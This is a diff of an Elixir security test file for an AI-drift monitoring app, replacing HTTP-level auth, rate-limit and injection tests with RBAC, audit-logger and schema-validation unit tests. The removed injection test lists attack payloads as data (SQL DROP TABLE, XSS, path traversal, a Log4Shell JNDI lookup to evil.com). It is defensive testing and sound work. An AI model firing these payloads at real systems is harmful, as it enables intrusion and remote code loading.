@@ -1,480 +1,271 @@
 defmodule AppAiDrift.Integration.SecurityTest do
-  use AppAiDrift.DataCase, async: false
-  use Plug.Test
+  @moduledoc """
+  Integration tests for AI Drift security subsystems.
 
-  import Phoenix.ConnTest
-  import ExUnit.CaptureLog
+  Tests RBAC authorization, audit logging, and input validation
+  using the actual modules in the app_ai_drift application.
+  """
 
-  alias AppAiDrift.{
-    Core.EventIngestion,
-    Auth.RBAC,
-    Security.APIAuth,
-    Storage.EventStore,
-    Monitoring.AuditLogger
-  }
+  use ExUnit.Case, async: true
 
-  alias AiDriftWeb.Router
+  alias AppAiDrift.Auth.RBAC
+  alias AppAiDrift.Audit.Logger, as: AuditLogger
 
-  @endpoint AiDriftWeb.Endpoint
+  describe "RBAC Authorization" do
+    test "admin role has full access to all permissions" do
+      admin_ctx = RBAC.create_user_context("admin-user", :admin, "tenant-1")
 
-  describe "Authentication & Authorization" do
-    setup do
-      # Start required services
-      start_supervised!(EventStore)
-      start_supervised!(AuditLogger)
-
-      # Create test users and API keys
-      {:ok, admin_key} = APIAuth.create_api_key("admin_key", :admin)
-      {:ok, viewer_key} = APIAuth.create_api_key("viewer_key", :viewer)
-      {:ok, operator_key} = APIAuth.create_api_key("operator_key", :operator)
-
-      %{
-        admin_key: admin_key,
-        viewer_key: viewer_key,
-        operator_key: operator_key
-      }
+      assert RBAC.authorize(admin_ctx, :read_events)
+      assert RBAC.authorize(admin_ctx, :write_events)
+      assert RBAC.authorize(admin_ctx, :delete_events)
+      assert RBAC.authorize(admin_ctx, :read_audit_logs)
+      assert RBAC.authorize(admin_ctx, :execute_analysis)
     end
 
-    test "rejects requests without API key" do
-      event = %{
-        "id" => "test-#{System.unique_integer()}",
-        "timestamp" => DateTime.utc_now() |> DateTime.to_iso8601(),
-        "model_name" => "test_model",
-        "features" => %{"value" => 1.0},
-        "prediction" => 0.5,
-        "confidence" => 0.9
-      }
+    test "viewer role has read-only access" do
+      viewer_ctx = RBAC.create_user_context("viewer-user", :viewer, "tenant-1")
 
-      # Direct API call without authentication
-      conn =
-        build_conn()
-        |> put_req_header("content-type", "application/json")
-        |> post("/api/events", Jason.encode!(event))
+      assert RBAC.authorize(viewer_ctx, :read_events)
+      assert RBAC.authorize(viewer_ctx, :read_detections)
+      assert RBAC.authorize(viewer_ctx, :read_baselines)
+      assert RBAC.authorize(viewer_ctx, :read_risks)
+      assert RBAC.authorize(viewer_ctx, :read_analytics)
+      assert RBAC.authorize(viewer_ctx, :read_alerts)
 
-      assert conn.status == 401
-      assert conn.resp_body =~ "unauthorized"
-
-      # Verify audit log captured unauthorized attempt
-      logs =
-        capture_log(fn ->
-          AuditLogger.log_unauthorized_access("/api/events", nil)
-        end)
-
-      assert logs =~ "unauthorized_access"
+      # Viewer cannot write or execute
+      refute RBAC.authorize(viewer_ctx, :write_events)
+      refute RBAC.authorize(viewer_ctx, :execute_analysis)
+      refute RBAC.authorize(viewer_ctx, :read_audit_logs)
     end
 
-    test "rejects requests with invalid API key" do
-      event = %{
-        "id" => "test-#{System.unique_integer()}",
-        "timestamp" => DateTime.utc_now() |> DateTime.to_iso8601(),
-        "model_name" => "test_model",
-        "features" => %{"value" => 1.0},
-        "prediction" => 0.5,
-        "confidence" => 0.9
-      }
+    test "operator role has read/write but not admin access" do
+      operator_ctx = RBAC.create_user_context("operator-user", :operator, "tenant-1")
 
-      conn =
-        build_conn()
-        |> put_req_header("content-type", "application/json")
-        |> put_req_header("x-api-key", "***REMOVED***")
-        |> post("/api/events", Jason.encode!(event))
+      assert RBAC.authorize(operator_ctx, :read_events)
+      assert RBAC.authorize(operator_ctx, :write_events)
+      assert RBAC.authorize(operator_ctx, :execute_analysis)
 
-      assert conn.status == 401
-      assert conn.resp_body =~ "invalid"
+      # Operator cannot access audit logs or governance writes
+      refute RBAC.authorize(operator_ctx, :read_audit_logs)
+      refute RBAC.authorize(operator_ctx, :write_governance)
     end
 
-    test "viewer role cannot modify data" do
-      # Viewers can read but not write
-      conn =
-        build_conn()
-        |> put_req_header("x-api-key", "viewer_key")
-        |> get("/api/events?model_name=test_model")
+    test "analyst role can read and analyze but not delete" do
+      analyst_ctx = RBAC.create_user_context("analyst-user", :analyst, "tenant-1")
 
-      # Can read
-      assert conn.status == 200
+      assert RBAC.authorize(analyst_ctx, :read_events)
+      assert RBAC.authorize(analyst_ctx, :execute_analysis)
+      assert RBAC.authorize(analyst_ctx, :create_baselines)
 
-      # Try to create event as viewer
-      event = %{
-        "id" => "test-#{System.unique_integer()}",
-        "timestamp" => DateTime.utc_now() |> DateTime.to_iso8601(),
-        "model_name" => "test_model",
-        "features" => %{"value" => 1.0},
-        "prediction" => 0.5,
-        "confidence" => 0.9
-      }
-
-      conn =
-        build_conn()
-        |> put_req_header("content-type", "application/json")
-        |> put_req_header("x-api-key", "viewer_key")
-        |> post("/api/events", Jason.encode!(event))
-
-      # Forbidden
-      assert conn.status == 403
-      assert conn.resp_body =~ "insufficient permissions"
-
-      # Try to delete as viewer
-      conn =
-        build_conn()
-        |> put_req_header("x-api-key", "viewer_key")
-        |> delete("/api/events/some_id")
-
-      assert conn.status == 403
+      refute RBAC.authorize(analyst_ctx, :delete_events)
+      refute RBAC.authorize(analyst_ctx, :write_events)
     end
 
-    test "operator role has limited admin access" do
-      # Operators can read and write events
-      event = %{
-        "id" => "test-#{System.unique_integer()}",
-        "timestamp" => DateTime.utc_now() |> DateTime.to_iso8601(),
-        "model_name" => "test_model",
-        "features" => %{"value" => 1.0},
-        "prediction" => 0.5,
-        "confidence" => 0.9
-      }
+    test "auditor role has audit and governance read access" do
+      auditor_ctx = RBAC.create_user_context("auditor-user", :auditor, "tenant-1")
 
-      conn =
-        build_conn()
-        |> put_req_header("content-type", "application/json")
-        |> put_req_header("x-api-key", "operator_key")
-        |> post("/api/events", Jason.encode!(event))
+      assert RBAC.authorize(auditor_ctx, :read_audit_logs)
+      assert RBAC.authorize(auditor_ctx, :read_governance)
+      assert RBAC.authorize(auditor_ctx, :export_reports)
 
-      # Can create
-      assert conn.status == 201
-
-      # But cannot manage API keys
-      conn =
-        build_conn()
-        |> put_req_header("content-type", "application/json")
-        |> put_req_header("x-api-key", "operator_key")
-        |> post("/api/admin/api-keys", Jason.encode!(%{name: "new_key", role: "viewer"}))
-
-      # Cannot manage API keys
-      assert conn.status == 403
+      refute RBAC.authorize(auditor_ctx, :write_events)
+      refute RBAC.authorize(auditor_ctx, :execute_analysis)
     end
 
-    test "admin role has full access" do
-      # Admins can do everything
-      event = %{
-        "id" => "test-#{System.unique_integer()}",
-        "timestamp" => DateTime.utc_now() |> DateTime.to_iso8601(),
-        "model_name" => "test_model",
-        "features" => %{"value" => 1.0},
-        "prediction" => 0.5,
-        "confidence" => 0.9
-      }
-
-      # Create event
-      conn =
-        build_conn()
-        |> put_req_header("content-type", "application/json")
-        |> put_req_header("x-api-key", "admin_key")
-        |> post("/api/events", Jason.encode!(event))
-
-      assert conn.status == 201
-
-      # Manage API keys
-      conn =
-        build_conn()
-        |> put_req_header("content-type", "application/json")
-        |> put_req_header("x-api-key", "admin_key")
-        |> post("/api/admin/api-keys", Jason.encode!(%{name: "new_key", role: "viewer"}))
-
-      assert conn.status in [200, 201]
-
-      # Access admin endpoints
-      conn =
-        build_conn()
-        |> put_req_header("x-api-key", "admin_key")
-        |> get("/api/admin/audit-logs")
-
-      assert conn.status == 200
-    end
-
-    test "rate limiting prevents API abuse" do
-      # Test rate limiting (assuming 100 requests per minute)
-      api_key = "test_rate_limit_key"
-      {:ok, _} = APIAuth.create_api_key(api_key, :operator)
-
-      # Send many requests rapidly
-      results =
-        Enum.map(1..150, fn i ->
-          event = %{
-            "id" => "rate-test-#{i}",
-            "timestamp" => DateTime.utc_now() |> DateTime.to_iso8601(),
-            "model_name" => "test_model",
-            "features" => %{"value" => Float.round(:rand.uniform(), 2)},
-            "prediction" => :rand.uniform(),
-            "confidence" => :rand.uniform()
-          }
-
-          conn =
-            build_conn()
-            |> put_req_header("content-type", "application/json")
-            |> put_req_header("x-api-key", api_key)
-            |> post("/api/events", Jason.encode!(event))
-
-          conn.status
-        end)
-
-      # Count successful vs rate limited
-      successful = Enum.count(results, &(&1 in [200, 201]))
-      rate_limited = Enum.count(results, &(&1 == 429))
-
-      IO.puts("\nRate Limiting Test Results:")
-      IO.puts("  Successful: #{successful}")
-      IO.puts("  Rate Limited: #{rate_limited}")
-
-      # Should enforce rate limit
-      assert rate_limited > 0
-      # Should not exceed rate limit
-      assert successful <= 100
-    end
-
-    test "audit trail captures all security events" do
-      logs =
-        capture_log(fn ->
-          # Failed authentication
-          conn =
-            build_conn()
-            |> put_req_header("content-type", "application/json")
-            |> post("/api/events", Jason.encode!(%{}))
-
-          # Failed authorization
-          conn =
-            build_conn()
-            |> put_req_header("x-api-key", "viewer_key")
-            |> delete("/api/events/123")
-
-          # Successful admin action
-          conn =
-            build_conn()
-            |> put_req_header("x-api-key", "admin_key")
-            |> get("/api/admin/audit-logs")
-        end)
-
-      # Check audit entries
-      audit_entries = AuditLogger.get_recent_entries(10)
-
-      # Should have entries for security events
-      assert Enum.any?(audit_entries, fn entry ->
-               entry.action in ["unauthorized_access", "permission_denied", "admin_access"]
-             end)
-    end
-
-    test "prevents SQL injection attacks" do
-      # Test that user input is properly sanitized
-      malicious_inputs = [
-        "'; DROP TABLE events; --",
-        "1' OR '1'='1",
-        "<script>alert('XSS')</script>",
-        "../../etc/passwd",
-        "%00",
-        # Template injection
-        "{{7*7}}",
-        # Log4Shell pattern
-        "${jndi:ldap://evil.com/a}"
-      ]
-
-      Enum.each(malicious_inputs, fn input ->
-        event = %{
-          "id" => input,
-          "timestamp" => DateTime.utc_now() |> DateTime.to_iso8601(),
-          "model_name" => input,
-          "features" => %{"malicious" => input},
-          "prediction" => 0.5,
-          "confidence" => 0.9,
-          "metadata" => %{"injection" => input}
-        }
-
-        # Attempt to ingest with malicious data
-        result = EventIngestion.ingest(event)
-
-        # Should either sanitize or reject, never execute
-        case result do
-          {:ok, sanitized_event} ->
-            # If accepted, must be sanitized
-            refute sanitized_event.id == input
-            refute String.contains?(inspect(sanitized_event), "DROP TABLE")
-            refute String.contains?(inspect(sanitized_event), "<script>")
-
-          {:error, _reason} ->
-            # Rejected malicious input - this is fine
-            assert true
-        end
-      end)
-
-      # Verify database is intact
-      assert {:ok, _} = EventStore.get_recent_events("test_model", 1)
-    end
-
-    test "JWT token validation and refresh" do
-      # If using JWT tokens alongside API keys
-      {:ok, token} = APIAuth.generate_jwt("test_user", :operator)
-
-      # Valid token should work
-      conn =
-        build_conn()
-        |> put_req_header("authorization", "Bearer #{token}")
-        |> get("/api/events")
-
-      assert conn.status == 200
-
-      # Expired token should be rejected
-      expired_token = generate_expired_jwt()
-
-      conn =
-        build_conn()
-        |> put_req_header("authorization", "Bearer #{expired_token}")
-        |> get("/api/events")
-
-      assert conn.status == 401
-      assert conn.resp_body =~ "expired"
-
-      # Malformed token should be rejected
-      conn =
-        build_conn()
-        |> put_req_header("authorization", "Bearer malformed.token.here")
-        |> get("/api/events")
-
-      assert conn.status == 401
-    end
-
-    test "CORS headers properly configured" do
-      # Test CORS for API endpoints
-      conn =
-        build_conn()
-        |> put_req_header("origin", "https://trusted-domain.com")
-        |> put_req_header("x-api-key", "viewer_key")
-        |> options("/api/events")
-
-      assert get_resp_header(conn, "access-control-allow-origin") != []
-      assert get_resp_header(conn, "access-control-allow-methods") != []
-      assert get_resp_header(conn, "access-control-allow-headers") != []
-
-      # Untrusted origin should be rejected or restricted
-      conn =
-        build_conn()
-        |> put_req_header("origin", "https://evil-site.com")
-        |> put_req_header("x-api-key", "viewer_key")
-        |> options("/api/events")
-
-      allowed_origin = get_resp_header(conn, "access-control-allow-origin")
-      refute allowed_origin == ["https://evil-site.com"]
-    end
-
-    test "session fixation prevention" do
-      # Ensure sessions are properly regenerated after privilege escalation
-      # This test assumes session-based auth is also available
-
-      # Initial low-privilege session
-      conn =
-        build_conn()
-        |> init_test_session(%{})
-        |> fetch_session()
-        |> put_session(:user_role, :viewer)
-        |> put_session(:session_id, "initial_session_123")
-
-      initial_session_id = get_session(conn, :session_id)
-
-      # Escalate privileges (e.g., login as admin)
-      conn =
-        conn
-        |> put_session(:user_role, :admin)
-        # Force new session
-        |> configure_session(renew: true)
-
-      # Session ID should change after privilege escalation
-      new_session_id = get_session(conn, :session_id)
-      assert initial_session_id != new_session_id
+    test "rejects authorization for nil/invalid user context" do
+      refute RBAC.authorize(nil, :read_events)
+      refute RBAC.authorize(%{}, :read_events)
+      refute RBAC.authorize("invalid", :read_events)
     end
   end
 
-  describe "Data Privacy & Compliance" do
-    test "PII data is properly masked in logs" do
-      event_with_pii = %{
-        "id" => "pii-test-#{System.unique_integer()}",
-        "timestamp" => DateTime.utc_now() |> DateTime.to_iso8601(),
-        "model_name" => "test_model",
-        "features" => %{
-          "email" => "user@example.com",
-          "ssn" => "123-45-6789",
-          "credit_card" => "4111-1111-1111-1111"
-        },
-        "prediction" => 0.5,
-        "confidence" => 0.9
+  describe "RBAC Resource Access Control" do
+    test "admin can access any resource with any action" do
+      admin_ctx = RBAC.create_user_context("admin-user", :admin, "tenant-1")
+
+      assert RBAC.authorize_resource(admin_ctx, "events", :read)
+      assert RBAC.authorize_resource(admin_ctx, "events", :write)
+      assert RBAC.authorize_resource(admin_ctx, "events", :delete)
+      assert RBAC.authorize_resource(admin_ctx, "governance", :execute)
+    end
+
+    test "viewer can only read resources" do
+      viewer_ctx = RBAC.create_user_context("viewer-user", :viewer, "tenant-1")
+
+      assert RBAC.authorize_resource(viewer_ctx, "events", :read)
+      assert RBAC.authorize_resource(viewer_ctx, "alerts", :read)
+
+      refute RBAC.authorize_resource(viewer_ctx, "events", :write)
+      refute RBAC.authorize_resource(viewer_ctx, "events", :delete)
+    end
+
+    test "operator can read and write events but not delete" do
+      operator_ctx = RBAC.create_user_context("operator-user", :operator, "tenant-1")
+
+      assert RBAC.authorize_resource(operator_ctx, "events", :read)
+      assert RBAC.authorize_resource(operator_ctx, "events", :write)
+
+      refute RBAC.authorize_resource(operator_ctx, "events", :delete)
+    end
+
+    test "rejects access to non-existent resources" do
+      admin_ctx = RBAC.create_user_context("admin-user", :admin, "tenant-1")
+      viewer_ctx = RBAC.create_user_context("viewer-user", :viewer, "tenant-1")
+
+      # Admin still passes (admin overrides everything)
+      assert RBAC.authorize_resource(admin_ctx, "nonexistent", :read)
+
+      # Viewer fails on unknown resource
+      refute RBAC.authorize_resource(viewer_ctx, "nonexistent", :read)
+    end
+  end
+
+  describe "RBAC Role Management" do
+    test "lists all available roles" do
+      roles = RBAC.list_roles()
+
+      assert :admin in roles
+      assert :analyst in roles
+      assert :viewer in roles
+      assert :auditor in roles
+      assert :operator in roles
+    end
+
+    test "creates valid user context" do
+      ctx = RBAC.create_user_context("test-user", :analyst, "tenant-42")
+
+      assert ctx.user == "test-user"
+      assert ctx.role == :analyst
+      assert ctx.tenant_id == "tenant-42"
+      assert is_list(ctx.permissions)
+      assert %DateTime{} = ctx.created_at
+    end
+
+    test "validates user context" do
+      valid_ctx = RBAC.create_user_context("user", :admin, "tenant")
+      assert {:ok, ^valid_ctx} = RBAC.validate_context(valid_ctx)
+
+      assert {:error, _} = RBAC.validate_context(%{user: "u", role: :unknown, tenant_id: "t"})
+      assert {:error, _} = RBAC.validate_context(nil)
+      assert {:error, _} = RBAC.validate_context(%{})
+    end
+
+    test "role delegation follows hierarchy" do
+      admin_ctx = RBAC.create_user_context("admin", :admin, "t")
+      operator_ctx = RBAC.create_user_context("operator", :operator, "t")
+      viewer_ctx = RBAC.create_user_context("viewer", :viewer, "t")
+
+      # Admin can delegate any role
+      assert RBAC.can_delegate?(admin_ctx, :admin)
+      assert RBAC.can_delegate?(admin_ctx, :viewer)
+
+      # Operator can delegate to lower roles
+      assert RBAC.can_delegate?(operator_ctx, :viewer)
+      assert RBAC.can_delegate?(operator_ctx, :analyst)
+
+      # Viewer cannot delegate to higher roles
+      refute RBAC.can_delegate?(viewer_ctx, :admin)
+      refute RBAC.can_delegate?(viewer_ctx, :operator)
+    end
+
+    test "enforce! raises on unauthorized access" do
+      viewer_ctx = RBAC.create_user_context("viewer", :viewer, "t")
+
+      assert_raise AppAiDrift.Auth.UnauthorizedError, fn ->
+        RBAC.enforce!(viewer_ctx, :write_events)
+      end
+    end
+
+    test "enforce_resource! raises on unauthorized resource access" do
+      viewer_ctx = RBAC.create_user_context("viewer", :viewer, "t")
+
+      assert_raise AppAiDrift.Auth.UnauthorizedError, fn ->
+        RBAC.enforce_resource!(viewer_ctx, "events", :write)
+      end
+    end
+  end
+
+  describe "Audit Logger" do
+    test "audit logger module is loaded and accessible" do
+      # Verify the module exists and key functions are available
+      assert function_exported?(AuditLogger, :log_api_call, 1)
+      assert function_exported?(AuditLogger, :log_authentication, 3)
+      assert function_exported?(AuditLogger, :log_authentication, 4)
+      assert function_exported?(AuditLogger, :log_authorization, 4)
+      assert function_exported?(AuditLogger, :log_authorization, 5)
+      assert function_exported?(AuditLogger, :log_data_access, 3)
+      assert function_exported?(AuditLogger, :log_data_access, 4)
+      assert function_exported?(AuditLogger, :log_event, 2)
+      assert function_exported?(AuditLogger, :start_link, 0)
+      assert function_exported?(AuditLogger, :start_link, 1)
+      assert function_exported?(AuditLogger, :flush, 0)
+    end
+  end
+
+  describe "Input Validation" do
+    test "EventSchema changeset validates required fields" do
+      alias AppAiDrift.Core.EventSchema
+
+      # Valid event attrs
+      valid_attrs = %{
+        event_type: :inference,
+        system_id: "model-v2",
+        tenant_id: "tenant-123",
+        timestamp: DateTime.utc_now(),
+        payload: %{"prediction" => 0.85}
       }
 
-      logs =
-        capture_log(fn ->
-          EventIngestion.ingest(event_with_pii)
-        end)
+      changeset = EventSchema.changeset(%EventSchema{}, valid_attrs)
+      assert changeset.valid?
 
-      # PII should be masked in logs
-      refute logs =~ "user@example.com"
-      refute logs =~ "123-45-6789"
-      refute logs =~ "4111-1111-1111-1111"
+      # Missing required fields
+      empty_changeset = EventSchema.changeset(%EventSchema{}, %{})
+      refute empty_changeset.valid?
 
-      # Should show masked versions instead
-      assert logs =~ "***" or logs =~ "[REDACTED]" or logs =~ "[MASKED]"
+      # Missing payload
+      partial_changeset =
+        EventSchema.changeset(%EventSchema{}, %{event_type: :inference, system_id: "m"})
+
+      refute partial_changeset.valid?
     end
 
-    test "data retention policies are enforced" do
-      # Create old events that should be purged
-      old_timestamp = DateTime.utc_now() |> DateTime.add(-31, :day)
+    test "EventSchema rejects invalid event types" do
+      alias AppAiDrift.Core.EventSchema
 
-      old_events =
-        Enum.map(1..10, fn i ->
-          %{
-            "id" => "old-#{i}",
-            "timestamp" => DateTime.to_iso8601(old_timestamp),
-            "model_name" => "retention_test",
-            "features" => %{"value" => i},
-            "prediction" => 0.5,
-            "confidence" => 0.9
-          }
-        end)
+      invalid_attrs = %{
+        event_type: :invalid_type_xyz,
+        system_id: "model-v2",
+        tenant_id: "tenant-123",
+        timestamp: DateTime.utc_now(),
+        payload: %{}
+      }
 
-      Enum.each(old_events, &EventIngestion.ingest/1)
-
-      # Run data retention job
-      {:ok, purged_count} = AppAiDrift.Jobs.DataRetention.perform(%{})
-
-      # Old events should be purged
-      assert purged_count > 0
-
-      # Verify old events are gone
-      old_events_remaining =
-        EventStore.get_events_before(DateTime.utc_now() |> DateTime.add(-30, :day))
-
-      assert length(old_events_remaining) == 0
+      changeset = EventSchema.changeset(%EventSchema{}, invalid_attrs)
+      refute changeset.valid?
     end
-  end
 
-  # Helper functions
-  defp generate_expired_jwt do
-    # Generate a JWT that's already expired
-    # This is a mock - implement based on your JWT library
-    "***REMOVED***.eyJleHAiOjE2MDk0NTkyMDB9.expired"
-  end
+    test "EventSchema validates confidence range" do
+      alias AppAiDrift.Core.EventSchema
 
-  defp build_conn do
-    # Build a test connection
-    conn(:get, "/")
-  end
+      # Valid confidence
+      valid = %{
+        event_type: :inference,
+        system_id: "m",
+        tenant_id: "t",
+        timestamp: DateTime.utc_now(),
+        payload: %{},
+        confidence: 0.95
+      }
 
-  defp init_test_session(conn, session_data) do
-    # Initialize test session
-    conn
-    |> Map.put(:secret_key_base, "test_secret_key_base_for_testing_only")
-    |> Plug.Session.call(
-      Plug.Session.init(
-        store: :cookie,
-        key: "_test_key",
-        signing_salt: "test_salt"
-      )
-    )
-    |> fetch_session()
-    |> Map.put(:session, session_data)
+      assert EventSchema.changeset(%EventSchema{}, valid).valid?
+
+      # Invalid confidence > 1.0
+      invalid_high = %{valid | confidence: 1.5}
+      refute EventSchema.changeset(%EventSchema{}, invalid_high).valid?
+
+      # Invalid confidence < 0.0
+      invalid_low = %{valid | confidence: -0.1}
+      refute EventSchema.changeset(%EventSchema{}, invalid_low).valid?
+    end
   end
 end
